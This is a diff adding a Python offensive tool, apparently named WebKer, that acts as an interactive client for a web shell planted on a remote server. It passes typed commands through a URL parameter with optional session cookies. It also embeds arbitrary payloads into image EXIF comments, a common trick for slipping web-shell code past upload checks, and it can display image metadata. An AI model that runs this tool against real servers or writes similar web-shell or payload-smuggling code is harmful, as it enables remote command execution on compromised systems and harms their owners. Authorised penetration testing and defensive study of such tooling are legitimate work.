@@ -1,0 +1,247 @@
+VERSION = "1.0.0"
+
+import requests
+import argparse
+import re
+import exiftool
+import os
+from bs4 import BeautifulSoup
+from urllib.parse import urlparse
+from rich.console import Console
+from rich.table import Table
+from rich import box
+
+class WebKer:
+    def __init__(self, url = None, parameter=None, method=None, image_path=None, payload=None,  cookie=None):
+        self.url = url
+        self.parameter = parameter
+        self.method = method
+        self.image_path = image_path
+        self.payload = payload
+        self.cookie = cookie
+        self.banner()
+        self.color()
+        self.console = Console()
+
+    def banner(self):
+        art = rf"""
+
+.  .   .  .  .      
+|  | _ |_ |_/  _ ._.
+|/\|(/,[_)|  \(/,[  {VERSION}
+        
+        """
+
+        print(f'{art}')
+
+    def color(self):
+        os.system("color")
+
+        self.red = "\033[31m"
+        self.white = "\033[0m"
+        self.green = "\033[32m"
+        self.light_blue = "\033[94m"
+
+    def execute_command(self):
+        try:
+           
+           # When the URL starts with "http://"
+            if self.url.startswith("http://"):
+
+                # Check if the URL is a localhost address
+                localhost_pattern = (
+                    r"^http://(?:localhost|127\.0\.0\.1|\[::1\])"
+                    r"(?::\d+)?(?:[/?#]|$)"
+                )
+
+                if re.match(localhost_pattern, self.url, re.IGNORECASE):
+                    target_url = self.url
+
+                # when the URL not a localhost address, replace "http://" with "https://"
+                else:
+                    target_url = self.url.replace("http://", "https://", 1)
+
+            # when the URL does not start with "http://" or "https://", prepend "https://"
+            elif not self.url.startswith("https://"):
+                target_url = "https://" + self.url.lstrip("http://")
+
+            # when the URL starts with "https://", use it as is
+            else:
+                target_url = self.url
+
+            headers = {
+                "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/58.0.3029.110 Safari/537.3"
+            }
+
+            if self.cookie:
+                headers["Cookie"] = self.cookie
+
+            if self.method.upper() == "GET":
+
+                try:
+
+                    while True:
+                        command = input("[*] WebKer > ").strip().lower()
+
+                        if command == "exit":
+                            print('\n[*] Exiting WebKer...')
+                            break
+
+                        parsed = urlparse(target_url)
+
+                        if parsed.query:
+                            full_url = f"{target_url}&{self.parameter}={command}"
+
+                        else:
+                            full_url = f"{target_url}?{self.parameter}={command}"
+
+                        response = requests.get(
+                            full_url,
+                            headers=headers,
+                            timeout=10
+                        )
+                        
+                        if response.status_code == 200:
+                            soup = BeautifulSoup(response.text, 'html.parser')
+                            text = soup.get_text(separator=" ", strip=True)
+                            print(f"\n{text}\n")
+                        else:
+                            print(f"Error: {response.status_code}")
+                    
+                except KeyboardInterrupt:
+                    print("\n[!] Ctrl+C detected!")
+              
+        except Exception as e:
+            return f"Error: {e}"
+        
+    def steganografi(self):
+        if not os.path.isfile(self.image_path):
+            print(
+                f"[{self.red}ERROR{self.white}] "
+                f"Image file not found: {self.image_path}"
+            )
+            return
+
+        try:
+            with exiftool.ExifToolHelper() as et:
+                et.set_tags(
+                    [self.image_path],
+                    {
+                        "Comment": self.payload
+                    }
+                )
+
+            print(
+                f"[{self.green}INFO{self.white}] "
+                "Image metadata updated successfully."
+            )
+
+        except Exception as e:
+            print(
+                f"[{self.red}ERROR{self.white}] "
+                f"Failed to update metadata: {e}"
+            )
+
+    def analyze_metadata(self):
+
+        try:
+            with exiftool.ExifToolHelper() as et:
+                metadata_list = et.get_metadata([self.image_path])
+
+            if not metadata_list:
+                self.console.print(
+                    "[yellow][!] Metadata not found.[/yellow]"
+                )
+                return
+
+            metadata = metadata_list[0]
+
+            table = Table(
+                title=f"Image Metadata: {os.path.basename(self.image_path)}",
+                box=box.ROUNDED,
+                border_style="bright_blue",
+                header_style="bold cyan",
+                show_lines=False
+            )
+
+            table.add_column("TAG", style="bold white", no_wrap=True)
+            table.add_column("VALUE", style="green", overflow="fold")
+
+            for tag, value in metadata.items():
+                table.add_row(str(tag), str(value))
+
+            self.console.print()
+            self.console.print(table)
+            self.console.print(
+                f"\n[bold green][+][/bold green] "
+                f"Total metadata: {len(metadata)}"
+            )
+
+        except Exception as e:
+            self.console.print(f"[bold red][ERROR][/bold red] {e}")
+        
+def parse_arguments():
+    parser = argparse.ArgumentParser(
+        description="WebKer is a web shell tool that allows you to execute commands on a remote server through a web interface."
+    )
+
+    parser.add_argument(
+        "-u", "--url",
+        help="The URL of the web shell to use"
+    )
+
+    parser.add_argument(
+        "-p", "--parameter",
+        help="The parameter to pass to the web shell"
+    )
+
+    parser.add_argument(
+        "-m", "--method",
+        help="The HTTP method to use (GET, POST, etc.)"
+    )
+
+    parser.add_argument(
+    "--cookie",
+    help="Cookie header for authenticated requests (e.g., 'sessionid=abc123; csrftoken=xyz456')"
+    )
+
+    parser.add_argument(
+        "-a", "--analyze",
+        metavar="IMAGE",
+        help="Analyze metadata of the specified image"
+    )
+
+    parser.add_argument(
+        "-s", "--steganografi",
+        metavar="IMAGE",
+        help="Image file whose metadata will be modified"
+    )
+
+    parser.add_argument(
+        "--payload", "--payload",
+        type=str,
+        help="Insert payload to be embedded in the image metadata (requires --steganografi)"
+    )
+
+    args = parser.parse_args()
+
+    return args
+
+if __name__ == "__main__":
+    args = parse_arguments()
+
+    if args.url and args.parameter and args.method:
+        webker = WebKer(args.url, args.parameter, args.method, cookie=args.cookie)
+        webker.execute_command()
+
+    elif args.steganografi and args.payload:
+        if args.payload is None:
+            print("--payload is required when using --steganografi")
+        else:
+            webker = WebKer(image_path=args.steganografi, payload=args.payload)
+            webker.steganografi()
+    elif args.analyze:
+        webker = WebKer(image_path=args.analyze)
+        webker.analyze_metadata()
+    else:
+        print("Please provide the required arguments: --url, --parameter, and --method for command execution, or --steganografi with --payload for metadata modification, or --analyze for metadata analysis.")
